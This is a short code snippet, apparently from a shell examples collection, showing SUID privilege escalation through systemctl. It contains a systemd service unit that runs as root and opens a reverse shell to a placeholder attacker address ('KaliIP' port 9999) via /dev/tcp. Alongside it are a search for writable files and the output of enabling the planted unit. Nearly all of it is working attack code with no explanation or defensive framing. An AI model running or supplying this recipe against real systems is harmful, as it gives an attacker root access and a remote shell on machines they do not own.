@@ -1,0 +1,4 @@
+__code-examples__shell__suid_privilege_escalation_systemctl__?
+[Unit] Description=roooooooooot  [Service] Type=simple User=root ExecStart=/bin/bash -c 'bash -i &gt;&amp; /dev/tcp/KaliIP/9999 0&gt;&amp;1'  [Install] WantedBy=multi-user.target 
+find -type f -maxdepth 2 -writable 
+/bin/systemctl enable /var/tmp/root.service Created symlink from /etc/systemd/system/multi-user.target.wants/root.service to /var/tmp/root.service Created symlink from /etc/systemd/system/root.service to /var/tmp/root.service 
